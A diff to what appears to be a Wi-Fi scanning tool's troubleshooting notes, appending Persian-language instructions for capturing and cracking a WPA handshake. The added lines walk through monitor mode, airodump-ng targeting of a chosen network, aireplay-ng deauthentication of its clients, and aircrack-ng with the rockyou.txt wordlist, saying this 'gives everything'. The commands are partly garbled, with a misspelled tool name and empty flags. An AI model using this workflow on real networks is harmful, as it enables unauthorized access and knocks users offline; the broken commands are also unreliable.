@@ -263,3 +263,33 @@ to `scan.log`. If visibility still differs from a manual scan, retain the run's
 `scan.log` and `scan-01.csv` for comparison (these contain nearby network IDs;
 review/redact before sharing). Missing password recovery is a separate issue:
 inspect the handshake/audit status rather than assuming a longer scan fixes it.
+
+اینا رو من میگم   
+
+sudo airomong-ng start wlan0mon 
+
+با این همه شبکه ها رو نشون میده   
+
+بعد اینو میزنیم و شبکه ای که انتخاب کردیم   
+
+sudo airodump-ng --bssid -c -w wlan0mon  
+
+اون جاهای خالی رو اطلاعات اون شبکه پر میکنی   
+
+بعد هم این
+
+sudo aireplay-ng --deauth 10  [mac address] wlan0mon
+
+
+
+اینجا handshake رو میگیریم 
+
+بعد 
+
+sudo aircrack-ng -w rockyou.txt capture.cap [handshake file]
+
+
+
+و بعد هم همه چی رو میده
+
+اون تیکه رو هم نزدم چون نمیزاشت بفرستم
